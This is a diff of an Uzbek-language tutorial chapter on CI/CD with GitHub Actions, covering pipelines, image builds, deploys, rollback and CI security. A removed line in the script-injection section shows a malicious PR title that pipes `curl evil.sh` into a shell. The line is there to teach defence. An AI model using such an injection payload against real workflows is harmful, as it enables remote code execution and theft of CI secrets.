@@ -8,40 +8,42 @@ zonename: DevOps
 roadmap: 30-hafta
 time: 8–10 soat
 versions: GitHub Actions (2026) · checkout v7 · setup-node v7 · build-push-action v7
-lead: Hozir TaskFlow’ni chiqarish uchun kimdir noutbukida testlarni ishga tushirishni (unutmasa), image qurishni, server’ga SSH bilan kirib migratsiya va `docker compose up` ni to‘g‘ri tartibda bajarishni eslashi kerak. Har qo‘lda bajariladigan qadam — xato manbai. **CI** (continuous integration) har o‘zgarishni avtomatik tekshiradi: lint, tiplar, testlar haqiqiy PostgreSQL va Redis bilan, build. **CD** (continuous delivery/deployment) tekshirilgan commit’dan image quradi, registry’ga qo‘yadi va server’ga bir xil, takrorlanadigan usulda chiqaradi. Bob GitHub Actions tushunchalarini, TaskFlow uchun CI workflow’ini, Docker image’larni GHCR’ga qurishni, migratsiya va sog‘liq tekshiruvi bilan deploy’ni, orqaga qaytarishni va — eng muhimi — CI’ning o‘zini xavfsiz qilishni (ta’minot zanjiri, sirlar, `pull_request_target`) beradi. Misol — shu qo‘llanmaning `.github/workflows` papkasi. Mashqlarda workflow YAML’larini yozasiz — testlar ularni tahlil qiladi.
+lead: Hozir yangi versiyani chiqarish uchun kimdir testlarni ishga tushirishni eslashi, image yig‘ishi, serverga kirib, buyruqlarni to‘g‘ri tartibda yozishi kerak. Bitta qadam unutilsa, sayt buziladi. **CI/CD** bu ishni o‘z zimmasiga oladi: yuborilgan kod o‘zi tekshiriladi va o‘zi chiqadi. Bobda GitHub Actions bilan tekshiruv, image yig‘ish, serverga chiqarish, eski versiyaga qaytish va shu jarayonning o‘zini himoya qilish tushuntiriladi.
 ---
 
 ## CI/CD nima
 
-::: sim cicd | Yashil yo‘l, yiqilgan test va avtomatik rollback.
+::: sim cicd | Hammasi yaxshi, test o‘tmadi va yangi versiya ishlamadi.
 :::
 
-**Vazifasi.** Kodni birlashtirish va chiqarishni **avtomatik, takrorlanuvchan va tez** qilish:
+**Bu nima.** **CI** (continuous integration) — har o‘zgarishni o‘zi tekshirish. **CD** (continuous delivery) — tekshirilganini o‘zi chiqarish.
 
-| Bosqich | Qachon | Nima | Natija |
+| Bosqich | Qachon | Nima qilinadi | Natija |
 |---|---|---|---|
-| **CI** | Har push va PR | Lint, typecheck, unit + integratsiya testlari, build, migratsiya tekshiruvi | PR’ga ✓ yoki ✗; ✗ bo‘lsa merge yo‘q |
-| **Delivery** | `main` ga merge | Docker image’lar qurilib, commit SHA tag’i bilan registry’ga | Istalgan payt chiqarishga tayyor artefakt |
-| **Deployment** | Avtomatik (staging) yoki tasdiq bilan (production) | Migratsiya → yangi konteynerlar → health check | Ishlayotgan yangi versiya yoki avtomatik orqaga qaytish |
+| **CI** | Har pull request’da | Uslub, tiplar, testlar, yig‘ish | Yashil ✓ yoki qizil ✗; qizil bo‘lsa, qo‘shib bo‘lmaydi |
+| **Delivery** | `main` ga qo‘shilganda | Image yig‘ilib, omborga qo‘yiladi | Istalgan payt chiqarsa bo‘ladi |
+| **Deployment** | O‘zi yoki tasdiqdan keyin | Jadvallar yangilanadi, yangi versiya ochiladi, tekshiriladi | Yangi versiya ishlaydi yoki eskisi qoladi |
 
-**Asosiy qoidalar:** `main` doim chiqarishga yaroqli (**trunk-based** — qisqa branch’lar, kichik PR’lar); bitta commit’dan **bitta image** quriladi va u staging’dan production’ga **o‘zgarmay** o‘tadi (muhitlar farqi — faqat env o‘zgaruvchilari); deploy — bitta tugma yoki avtomatik, qo‘lda SSH emas.
+**Qoidalar:** `main` dagi kod doim ishlaydigan bo‘lsin; bitta kod uchun **bitta image** yig‘iladi va u sinov serveridan haqiqiysiga **o‘zgarmasdan** o‘tadi; serverga qo‘lda kirib o‘zgartirilmaydi.
 
 ## GitHub Actions tushunchalari
 
-| Tushuncha | Nima |
+Qoidalar `.github/workflows/` papkasidagi YAML fayllarga yoziladi. So‘zlari:
+
+| So‘z | Nima |
 |---|---|
-| **Workflow** | `.github/workflows/*.yml` dagi fayl: qachon (`on`) va nima (`jobs`) |
-| **Event** | `push`, `pull_request`, `workflow_dispatch` (qo‘lda), `schedule` (cron), `workflow_run` (boshqa workflow tugagach), `release` |
-| **Job** | Alohida runner (VM) da bajariladigan qadamlar to‘plami; job’lar **parallel**, `needs` bilan ketma-ket |
-| **Step** | `run:` (shell buyrug‘i) yoki `uses:` (tayyor action) |
-| **Runner** | `ubuntu-latest` (GitHub’niki) yoki o‘zingizniki (self-hosted) |
-| **Action** | Qayta ishlatiladigan qadam: `actions/checkout`, `actions/setup-node`, `docker/build-push-action` |
-| **Secrets / Variables** | Maxfiy (`secrets.X`, logda yashiriladi) va oddiy (`vars.X`) sozlamalar; repo, environment yoki tashkilot darajasida |
-| **Environment** | `staging`, `production`: o‘z sirlari, himoya qoidalari (tasdiqlovchilar, kutish, branch cheklovi) |
-| **`GITHUB_TOKEN`** | Har ishga tushishda beriladigan vaqtinchalik token; huquqlari `permissions:` bilan |
+| **Workflow** | Bitta fayl: qachon ishga tushadi va nima qiladi |
+| **Event** | Nima ishga tushiradi: `push`, `pull_request`, `workflow_dispatch` (tugma), `schedule` (vaqt), `workflow_run` (boshqasi tugagach) |
+| **Job** | Alohida toza kompyuterda bajariladigan ish. Bir nechtasi bir vaqtda ketadi |
+| **Step** | Ichidagi bitta qadam: `run:` — buyruq, `uses:` — tayyor qadam |
+| **Runner** | Ish bajariladigan kompyuter: `ubuntu-latest` |
+| **Action** | Boshqalar yozgan tayyor qadam: `actions/checkout` — kodni oladi |
+| **Secrets / Variables** | Maxfiy (`secrets.X`) va oddiy (`vars.X`) sozlamalar |
+| **Environment** | `staging`, `production`: o‘z maxfiy qiymatlari va kim tasdiqlashi |
+| **`GITHUB_TOKEN`** | Har safar beriladigan vaqtinchalik kalit, huquqi `permissions:` bilan cheklanadi |
 
 ::: api on: { push, pull_request, workflow_dispatch, schedule } ¦ GitHub Actions
-Workflow’ni ishga tushiradigan hodisalar. Filtrlar: `branches`, `tags`, `paths` (faqat shu fayllar o‘zgarsa). `schedule` — cron (2026-martdan `timezone` bilan).
+Qachon ishga tushishini aytadi. `paths` bilan “faqat shu fayllar o‘zgarsa” deb cheklasa bo‘ladi.
 
 ```yaml
 on:
@@ -54,11 +56,11 @@ on:
       timezone: Asia/Tashkent         # dushanba 03:00 Toshkent vaqti
 ```
 
-**Tipik xato:** `pull_request_target` ni “fork PR’lariga sirlar kerak” deb ishlatish — u **asosiy repo huquqlari va sirlari** bilan ishlaydi; fork kodini checkout qilib bajarsa — repo egallanadi (“pwn request”). 2026-dekabrdan ochiq repolarda u standart holatda o‘chirilgan.
+**Tipik xato:** begona pull request uchun `pull_request_target` ishlatish. U **sizning maxfiy qiymatlaringiz** bilan ishlaydi: begona odam yozgan kodni shu yerda ishga tushirsangiz, repo’ni egallab oladi. 2026-dekabrdan ochiq repo’larda u odatda o‘chirilgan.
 :::
 
 ::: api jobs.<id>: { runs-on, needs, if, services, strategy, timeout-minutes } ¦ GitHub Actions
-Job — bitta toza VM. `needs` — bog‘liqlik (va oldingi job natijalari `needs.x.outputs`), `if` — shart, `services` — yon konteynerlar (PostgreSQL, Redis), `strategy.matrix` — bir job’ni bir nechta parametr bilan, `timeout-minutes` — osilib qolgan job (standart 360 daqiqa!) pulni yemasin.
+Bitta ish. `needs` — qaysisidan keyin, `if` — qanday shartda, `services` — yonida ochiladigan baza va Redis, `timeout-minutes` — necha daqiqada to‘xtatilsin (yozilmasa, 6 soatgacha osilib turadi).
 
 ```yaml
 jobs:
@@ -80,7 +82,7 @@ jobs:
 :::
 
 ::: api permissions · concurrency ¦ GitHub Actions
-`permissions` — `GITHUB_TOKEN` huquqlari: yuqorida **minimal** (`contents: read`), kerakli job’da kengaytiring (`packages: write` — GHCR’ga push, `id-token: write` — OIDC). `concurrency` — bir guruhda bitta ishga tushish: PR’da eski tekshiruvni bekor qilish, deploy’da esa **navbat** (bekor qilmaslik).
+`permissions` — kalitning huquqlari: umumiy joyda faqat o‘qish, yozish faqat kerakli ishda. `concurrency` — bir vaqtda bittasi ishlasin: pull request’da yangi kod kelsa, eski tekshiruv bekor qilinadi, chiqarishda esa **navbat kutiladi**.
 
 ```yaml
 permissions:
@@ -142,13 +144,23 @@ jobs:
       - run: npm run build
 ```
 
-- **Integratsiya testlari haqiqiy PostgreSQL va Redis bilan** (`services`) — mock’lar RLS, unikal cheklovlar, tranzaksiyalarni tekshirmaydi (5-bob).
-- **Migratsiya “drift” tekshiruvi:** `schema.prisma` o‘zgargan, lekin migratsiya yaratilmagan bo‘lsa — `migrate diff --exit-code` 2 qaytaradi va CI to‘xtaydi (6-bob). Migratsiyalar katalogini solishtirish uchun **shadow baza** kerak: `prisma.config.ts` da `datasource.shadowDatabaseUrl` (CI’da o‘sha PostgreSQL servisidagi ikkinchi baza, masalan `createdb taskflow_shadow`).
-- **Kesh:** `setup-node` `cache: npm` — `~/.npm` saqlanadi, `npm ci` tezlashadi. `node_modules` ni keshlamang — `npm ci` uni baribir o‘chiradi.
-- **Tezlik:** job’lar parallel (api, web, e2e); Playwright testlarini `--shard=1/4` bilan matrix’ga bo‘lish; `paths` filtri bilan hujjat o‘zgarishida og‘ir job’larni o‘tkazib yuborish.
-- **Branch himoyasi** (Settings → Rules): `main` ga faqat PR orqali, CI job’lari **majburiy** (required status checks), kamida bitta review, `.github/workflows/**` uchun CODEOWNERS.
+::: izoh
+`services:` :: Testlar uchun haqiqiy PostgreSQL va Redis ochiladi.
+`uses: actions/checkout@…` :: Kodni shu kompyuterga oladi. `@` dan keyingi uzun raqam — aynan qaysi versiyasi.
+`- run: npm ci` :: Kutubxonalarni o‘rnatadi.
+`npx prisma migrate diff…` :: Sxema o‘zgarib, migratsiya yozilmagan bo‘lsa, xato beradi (6-bob).
+`- run: npx prisma migrate deploy` :: Bo‘sh bazaga jadvallarni yaratadi.
+`- run: npm test -- --coverage` :: Testlar.
+:::
+
+- **Baza haqiqiy bo‘lsin.** Soxta baza takror qiymat, tranzaksiya va RLS’ni tekshirmaydi.
+- **Migratsiyani solishtirish** uchun ikkinchi bo‘sh baza kerak: `prisma.config.ts` da `datasource.shadowDatabaseUrl`.
+- **Tezlik:** `cache: npm` yuklab olinganlarni saqlaydi; ishlar bir vaqtda ketadi; faqat hujjat o‘zgarsa, og‘irlarini o‘tkazib yuborish mumkin (`paths`).
+- **`main` ni himoyalang** (Settings → Rules): faqat pull request orqali, tekshiruvlar **majburiy**, kamida bitta odam ko‘rgan.
 
 ## Image’lar: build va registry
+
+Tekshiruv o‘tgach, `main` dagi koddan image yig‘ilib, GitHub omboriga (**GHCR**) qo‘yiladi:
 
 ```yaml
   images:
@@ -184,13 +196,19 @@ jobs:
           sbom: true
 ```
 
-- **Tag — commit SHA** (`sha-3f2a…`): deploy aniq qaysi kod ekanini biladi, orqaga qaytish — oldingi SHA. `latest` faqat qulaylik uchun, deploy’da ishlatilmaydi.
-- **`cache-from/to: type=gha`** — BuildKit qatlam keshi CI ishga tushishlari orasida (9-bob): `npm ci` qatlami qayta ishlatiladi.
-- **Provenance va SBOM** — image qaysi repo, commit va workflow’dan qurilgani hamda ichidagi paketlar ro‘yxati image bilan birga saqlanadi (ta’minot zanjiri).
+::: izoh
+`needs: [api, web, e2e]` :: Faqat hamma tekshiruv o‘tgandan keyin.
+`packages: write` :: Omborga yozish huquqi — faqat shu ishga.
+`tags: type=sha,format=long` :: Image nomiga kodning aniq raqami qo‘yiladi.
+`cache-from: type=gha,scope=api` :: Oldingi yig‘ishdagi tayyor qatlamlar ishlatiladi (9-bob).
+`sbom: true` :: Ichida qanday paketlar borligi ro‘yxati ham saqlanadi.
+:::
+
+Nomida `latest` emas, **aniq raqam** bo‘lsin: serverda qaysi versiya turganini bilasiz va eskisiga oson qaytasiz.
 
 ## Deploy
 
-Bitta VPS uchun eng sodda ishonchli yo‘l — **SSH + Docker Compose** (shu qo‘llanmaning `deploy.yml` i):
+**Deploy** — yangi versiyani serverga chiqarish. Bitta server uchun eng sodda ishonchli yo‘l: SSH bilan kirib, Docker Compose’ni yangilash (shu qo‘llanma ham shunday):
 
 ```yaml
 name: Deploy
@@ -242,32 +260,43 @@ jobs:
           exit 1
 ```
 
-**Deploy strategiyalari:**
+::: izoh
+`workflow_run:` :: CI tugagandan keyin boshlanadi.
+`workflow_dispatch:` :: Yoki tugma bilan: eski versiyaga qaytish uchun raqamini yozasiz.
+`cancel-in-progress: false` :: Boshlangan chiqarishni yarmida to‘xtatmaydi.
+`environment:` :: `production` — maxfiy qiymatlari alohida, kimdir tasdiqlashi mumkin.
+`docker compose pull` :: Yangi image’ni yuklab oladi.
+`docker compose run --rm migrate` :: Avval jadvallarni yangilaydi.
+`docker compose up -d…` :: Keyin yangi versiyani ochadi.
+`curl -fsS https://taskflow.uz/api/health/ready` :: Bir daqiqagacha “tayyormisan?” deb so‘raydi. Javob bo‘lmasa, chiqarish “muvaffaqiyatsiz” deb belgilanadi.
+:::
 
-| Strategiya | Qanday | Uzilish | Qachon |
+**Chiqarish usullari:**
+
+| Usul | Qanday | Sayt to‘xtaydimi | Qachon |
 |---|---|---|---|
-| **Recreate** (`compose up -d`) | Eski konteyner to‘xtaydi, yangisi ko‘tariladi | Bir necha soniya | Kichik loyiha, tungi deploy |
-| **Rolling** | Nusxalar birma-bir almashtiriladi, har biri sog‘lom bo‘lgach keyingisi | Yo‘q | 2+ nusxa; Kubernetes, `docker rollout`, Kamal |
-| **Blue-green** | Yangi versiya yonida to‘liq ko‘tariladi, proxy bir zumda o‘tkaziladi | Yo‘q, bir zumda qaytish | Muhim tizimlar, ikki baravar resurs |
-| **Canary** | Trafikning 5% yangi versiyaga, metrikalar yaxshi bo‘lsa — ko‘proq | Yo‘q | Katta trafik, kuchli monitoring (12-bob) |
+| **Recreate** | Eskisi to‘xtaydi, yangisi ochiladi | Bir necha soniya | Kichik loyiha |
+| **Rolling** | Serverlar bittadan almashadi | Yo‘q | 2 va undan ko‘p nusxa |
+| **Blue-green** | Yangisi yonida to‘liq ochiladi, keyin birdan o‘tiladi | Yo‘q, bir zumda qaytsa ham bo‘ladi | Muhim tizimlar |
+| **Canary** | Avval 5 foiz odamga, yaxshi bo‘lsa ko‘proq | Yo‘q | Ko‘p foydalanuvchi |
 
-**Migratsiyalar va uzilishsiz deploy:** yangi va eski kod bir vaqtda ishlashi mumkin (rolling, blue-green) — shuning uchun migratsiyalar **orqaga mos** bo‘lishi kerak: expand → migrate → contract (6-bob). Ustunni o‘chirish — keyingi relizda, eski kod endi ishlatmagandan keyin.
+**Baza bilan ehtiyot bo‘ling.** Eski va yangi kod bir muddat birga ishlaydi. Migratsiya eski kodni buzmasin: avval qo‘shing, eskisini keyingi safar o‘chiring (6-bob).
 
-**Orqaga qaytish (rollback):** oldingi SHA bilan `workflow_dispatch` — image’lar registry’da bor, qayta qurish shart emas. Migratsiya orqaga qaytmaydi — shuning uchun migratsiyalar oldinga mos va kichik; ma’lumotni buzadigan o‘zgarish oldidan zaxira nusxa.
+**Eski versiyaga qaytish:** tugmani bosib, oldingi raqamni yozasiz, image omborda tayyor. Bazadagi o‘zgarish esa qaytmaydi, shuning uchun xavflisidan oldin zaxira nusxa oling.
 
-**Bulutga deploy:** uzoq muddatli kalitlar o‘rniga **OIDC** — `permissions: id-token: write` va bulut provayderi (AWS, GCP, Azure) GitHub’ning qisqa muddatli tokeniga ishonadi: repoda bulut sirlari umuman saqlanmaydi.
+**Bulutga chiqarishda** uzoq muddatli kalit saqlamang: **OIDC** bilan bulut GitHub’ga qisqa muddatli ruxsat beradi.
 
 ## CI xavfsizligi
 
-CI — eng kuchli huquqlarga ega tizimlardan biri: production sirlari, registry’ga yozish, server’ga SSH. Unga hujum — butun mahsulotga hujum (2025-yilda `tj-actions/changed-files` action’i buzilib, minglab repolarning sirlari loglarga chiqqan).
+Bu jarayonda hamma kalitlar bor: server, ombor, maxfiy qiymatlar. Uni buzgan odam butun mahsulotni oladi. 2025-yilda mashhur `tj-actions/changed-files` buzilib, minglab repo’larning kalitlari oshkor bo‘lgan.
 
-- **Action’larni commit SHA bilan mahkamlang:** `uses: actions/checkout@3d3c42e…  # v7.0.1`. Tag (`@v7`) ni muallif yoki buzg‘unchi boshqa commit’ga ko‘chirishi mumkin, SHA — yo‘q. Dependabot (`github-actions` ekotizimi) SHA’larni yangilab PR ochadi; `cooldown` — yangi relizdan keyin bir necha kun kutish.
-- **Minimal `permissions`**: yuqorida `contents: read`, yozish huquqi faqat kerakli job’da.
-- **`persist-credentials: false`** (`actions/checkout`) — token `.git/config` da qolib, keyingi qadamlar (yoki zararlangan paket skripti) ishlatmasin.
-- **Skript inyeksiyasi:** `run: echo "${{ github.event.pull_request.title }}"` — PR sarlavhasi `"; curl evil.sh | sh; "` bo‘lsa, buyruq bajariladi. Foydalanuvchi matnini **env orqali** bering: `env: { TITLE: ${{ github.event.pull_request.title }} }` va `run: echo "$TITLE"`.
-- **`pull_request_target` va `workflow_run`** — sirlar bilan ishlaydi; fork kodini hech qachon checkout qilib bajarmang. `actions/checkout@v7` bunday holatda fork kodini standart rad etadi; 2026-sentabrdan **workflow execution protections** — kim va qaysi hodisa workflow’ni ishga tushira olishini siyosat bilan cheklash.
-- **Sirlar:** environment darajasida (production sirlari faqat production job’ida); logga chiqarmang (`set -x` bilan ehtiyot); `secrets` fork PR’lariga berilmaydi — bu xususiyat, xato emas.
-- **Linterlar:** `actionlint` (sintaksis, ifodalar), `zizmor` (xavfsizlik: inyeksiya, mahkamlanmagan action’lar, ortiqcha huquqlar).
+- **Tayyor qadamlarni aniq raqam bilan yozing:** `actions/checkout@3d3c42e…`. `@v7` ni egasi (yoki uni buzgan odam) boshqa kodga almashtirishi mumkin, uzun raqamni — yo‘q. Dependabot ularni yangilab turadi.
+- **Huquq kam bo‘lsin:** umumiy joyda `contents: read`.
+- **`persist-credentials: false`** — kalit papkada qolib ketmasin.
+- **Begona matnni buyruq ichiga qo‘shmang.** `run: echo "${{ github.event.pull_request.title }}"` da sarlavhaga buyruq yozib yuborsa, u **bajariladi**. Matnni o‘zgaruvchi orqali bering: `env: { TITLE: ${{ … }} }`, keyin `run: echo "$TITLE"`.
+- **`pull_request_target` va `workflow_run`** da begona kodni ishga tushirmang.
+- **Maxfiy qiymatlar** faqat kerakli joyda tursin va jurnalga chiqmasin.
+- **Tekshiruvchilar:** `actionlint` — yozuv xatolari, `zizmor` — xavfsizlik xatolari.
 
 ::: rare
 - **Reusable workflow’lar** (`on: workflow_call`) va **composite action**’lar — bir xil CI’ni ko‘p repoda.
@@ -284,52 +313,52 @@ CI — eng kuchli huquqlarga ega tizimlardan biri: production sirlari, registry�
 
 | Vosita | Qachon |
 |---|---|
-| **GitLab CI/CD** | GitLab’da kod; kuchli o‘rnatilgan registry, environment’lar |
-| **Forgejo / Gitea Actions, Woodpecker** | O‘z serveringizda Git + CI, GitHub Actions sintaksisiga yaqin |
-| **CircleCI, Buildkite** | Katta monorepo’lar, nozik parallellik, o‘z agentlari |
-| **Jenkins** | Eski korporativ muhit, plaginlar |
-| **Dagger** | Pipeline’ni kod (TS/Go/Python) sifatida, lokal va CI’da bir xil |
-| **Kamal** | SSH orqali Docker’ni uzilishsiz deploy qilish vositasi (proxy + rolling) |
-| **Coolify, Dokku** | O‘z serveringizda PaaS: `git push` → deploy |
-| **Argo CD / Flux** | Kubernetes uchun GitOps |
+| **GitLab CI/CD** | Kod GitLab’da |
+| **Forgejo / Gitea Actions, Woodpecker** | Git ham, tekshiruv ham o‘z serveringizda |
+| **CircleCI, Buildkite** | Juda katta loyihalar |
+| **Jenkins** | Eski tashkilotlar |
+| **Dagger** | Qoidalarni YAML emas, kod bilan yozish |
+| **Kamal** | SSH orqali saytni to‘xtatmasdan chiqarish |
+| **Coolify, Dokku** | O‘z serveringizda “push qildim — chiqdi” |
+| **Argo CD / Flux** | Kubernetes |
 
 ## Tipik xatolar
 
-1. **Testlar faqat lokal** — CI yo‘q yoki majburiy emas (branch himoyasisiz).
-2. **Har muhit uchun alohida build** — staging’da sinalgan image production’ga bormaydi.
-3. **`latest` tag bilan deploy** — nima chiqqani noma’lum, orqaga qaytish yo‘q.
-4. **Migratsiya deploy’dan tashqarida** yoki orqaga mos emas — eski nusxalar yiqiladi.
-5. **Health check’siz deploy** — “muvaffaqiyatli” deploy, ishlamaydigan sayt.
-6. **Action’lar `@main`/`@v7` da** — ta’minot zanjiri hujumi.
-7. **`permissions` berilmagan** (keng standart huquqlar) yoki `write-all`.
-8. **`${{ github.event.* }}` to‘g‘ridan-to‘g‘ri `run:` ichida** — inyeksiya.
-9. **`timeout-minutes` yo‘q** — osilgan job 6 soat daqiqa yeydi.
-10. **Deploy’da `cancel-in-progress: true`** — yarim deploy, buzilgan holat.
+1. **Testlar faqat kompyuterda** — CI yo‘q yoki majburiy emas.
+2. **Har server uchun alohida yig‘ish** — sinalgani boshqa, chiqqani boshqa.
+3. **`latest` bilan chiqarish.**
+4. **Migratsiya unutilgan** yoki eski kodni buzadi.
+5. **Chiqqandan keyin tekshirilmaydi** — “muvaffaqiyatli”, lekin sayt ishlamaydi.
+6. **`@main` yoki `@v7`** — aniq raqam yozilmagan.
+7. **`permissions` yozilmagan.**
+8. **Begona matn `run:` ichida.**
+9. **`timeout-minutes` yo‘q.**
+10. **Chiqarish yarmida bekor qilinadi.**
 
 ## Xavfsizlik
 
-- **Eng kam huquq:** `permissions` har workflow’da, environment’larda tasdiqlovchilar va branch cheklovi; deploy kaliti server’da faqat `deploy` foydalanuvchisi (docker guruhi) uchun.
-- **Mahkamlangan bog‘liqliklar:** action’lar SHA bilan, `npm ci` lock fayl bilan, Dependabot `cooldown`.
-- **Sirlar** faqat kerakli job/environment’da; OIDC bilan uzoq muddatli bulut kalitlarisiz; sizib chiqqan sirni darhol aylantiring (rotate).
-- **Ishonchsiz kirish** (PR sarlavhasi, branch nomi, issue matni) — faqat env orqali, hech qachon `${{ }}` bilan `run:` ga emas.
-- **Fork PR’lari** sirlarsiz `pull_request` da; `pull_request_target`/`workflow_run` da fork kodi bajarilmaydi.
-- **Artefaktlar va loglarda sir yo‘q**; image’da `.env` yo‘q (9-bob).
-- **`.github/workflows/**`** o‘zgarishlari CODEOWNERS review’siz merge qilinmaydi.
+- **Eng kam huquq** har faylda; haqiqiy serverga chiqarishni kimdir tasdiqlaydi.
+- **Aniq versiyalar:** qadamlar uzun raqam bilan, kutubxonalar `npm ci` bilan.
+- **Maxfiy qiymatlar** faqat kerakli joyda; bilib qolingan bo‘lsa, darhol almashtiring.
+- **Begona matn** (sarlavha, branch nomi) faqat o‘zgaruvchi orqali.
+- **Begona pull request** maxfiy qiymatlarsiz tekshiriladi.
+- **Image va jurnalda** parol yo‘q.
+- **`.github/workflows/**`** o‘zgarsa, alohida odam ko‘rib chiqsin.
 
 ::: new GitHub Actions 2025–2026
-- **Narxlar** (2026-yanvar): GitHub runner’lari 39% gacha arzonlashdi; self-hosted runner uchun daqiqalik to‘lov rejasi keyinga qoldirildi; ochiq repolarda Actions bepul.
-- **YAML anchor’lar** (2025-sentabr) — `&` va `*` qo‘llab-quvvatlanadi, merge kalitlari (`<<`) — yo‘q.
-- **`case()` funksiyasi** (2026-yanvar): `${{ case(github.ref == 'refs/heads/main', 'production', 'staging') }}`.
-- **`schedule` da `timezone`** va **`environment` da `deployment: false`** (2026-mart) — muhit sirlari deployment yozuvisiz.
-- **Parallel qadamlar** (2026-iyun): `parallel:`, `background: true`, `wait`, `wait-all`, `cancel` (job’da bir vaqtda 10 tagacha).
-- **Workflow execution protections** (2026-sentabr, GA): actor va hodisa qoidalari; ochiq repolarda `pull_request_target` standart o‘chirilgan, 2026-yil 2-dekabrdan majburiy.
-- **`ubuntu-latest` → Ubuntu 26.04** (2026-oktabr–noyabr): Node 24, Docker 29, Compose 5, `sudo-rs`, Rust coreutils, `/tmp` — tmpfs.
-- **Action’lar:** `checkout@v7` (fork PR’larini `pull_request_target` da rad etadi), `setup-node@v7` (soxta `NODE_AUTH_TOKEN` yo‘q), `setup-python@v7`, Docker action’lari `setup-buildx@v4`, `login@v4`, `metadata@v6`, `build-push@v7` — hammasi node24 runtime’ida (runner ≥ 2.327.1).
+- **Narx** (2026-yanvar): GitHub kompyuterlari 39% gacha arzonlashdi, ochiq repo’larda bepul.
+- **YAML’da `&` va `*`** (2025-sentabr) ishlaydi, `<<` — yo‘q.
+- **`case()`** (2026-yanvar) — shartga qarab qiymat tanlash.
+- **`schedule` da `timezone`** (2026-mart) — Toshkent vaqti bilan.
+- **Bir vaqtda bajariladigan qadamlar** (2026-iyun): `parallel:`, `background: true`.
+- **Himoya** (2026-sentabr): kim va nima ishga tushira olishi cheklanadi; ochiq repo’larda `pull_request_target` odatda o‘chiq.
+- **`ubuntu-latest` → Ubuntu 26.04** (2026-kuz): Node 24, Docker 29, Compose 5.
+- **Yangi versiyalar:** `checkout@v7`, `setup-node@v7`, `build-push@v7`.
 :::
 
 ## Mashqlar
 
-Mashqlarda **workflow YAML**’ini yozasiz. Sandbox uni tahlil qiladi (`config.on`, `config.jobs.<id>.steps` …), testlar esa qoidalarni tekshiradi: trigger’lar, huquqlar, qadamlar tartibi, servislar, xavfsizlik. Action versiyalari uchun shu bobdagi SHA’lardan foydalaning (testlar ba’zan faqat action nomini, ba’zan mahkamlanganini tekshiradi).
+Mashqlarda **workflow YAML** faylini yozasiz. Sahifa uni o‘qiydi va testlar qoidalarni tekshiradi: qachon ishga tushadi, qanday huquqi bor, qadamlar tartibi, xavfsizlik. Tayyor qadamlarning uzun raqamlarini shu bobdan oling.
 
 :::: ex oson | Birinchi CI
 `ci.yml`: `main` ga push va har PR’da; `permissions: contents: read`; `test` job’i `ubuntu-latest` da, `timeout-minutes: 10`: checkout, `setup-node` (Node `26`, `cache: npm`), `npm ci`, `npm run lint`, `npm test`.
